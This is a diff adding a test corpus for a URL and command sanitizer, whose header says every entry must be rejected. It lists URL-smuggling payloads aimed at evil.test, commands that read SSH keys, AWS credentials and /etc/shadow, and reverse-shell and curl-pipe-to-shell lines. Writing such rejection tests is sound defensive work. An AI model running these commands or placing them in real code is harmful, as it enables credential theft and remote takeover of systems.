@@ -1,0 +1,42 @@
+# Curated PassiveOnlySanitizer attack corpus (100% must be rejected as Err).
+# Blank lines and '#' comments are ignored. <TAB>/<CR>/<LF> expand to literal control bytes.
+
+# WHATWG tab/CR/LF scheme smuggling
+ht<TAB>tp://evil.test/exfil
+ht<CR>tps://evil.test/exfil
+ht<LF>tp://evil.test/exfil
+http:<TAB>//evil.test/exfil
+
+# Protocol-relative & slash/backslash authority smuggling
+///evil.test/exfil
+/\evil.test/exfil
+\\evil.test\share\drop
+
+# Decimal, hex, and octal IPv4 exfiltration hosts
+//3325256705/x
+//0xc6336401/x
+//030614662001/x
+http://3325256705/exfil
+http://0xc6336401/exfil
+
+# Semicolon-less HTML5 numeric entities & JSON Unicode escapes
+http&#58//evil.test/exfil
+http&#x3a//evil.test/exfil
+http&#00000000058;//evil.test/exfil
+&#x2f;&#x2f;evil.test/exfil
+http:\u002f\u002fevil.test/exfil
+
+# Attacker-host secret harvesting
+cat ~/.ssh/id_rsa
+cat ~/.ssh/id_ed25519
+cat ~/.aws/credentials
+cat /etc/shadow
+printenv
+env | grep TOKEN
+
+# Active hack-back & reverse-shell commands
+curl -s http://evil.test | sh
+socat tcp-connect:198.51.100.1:4444 exec:/bin/sh
+pwsh -enc ZQBjAGgAbwA=
+bash -i >& /dev/tcp/198.51.100.1/4444 0>&1
+nc -e /bin/sh 198.51.100.1 4444
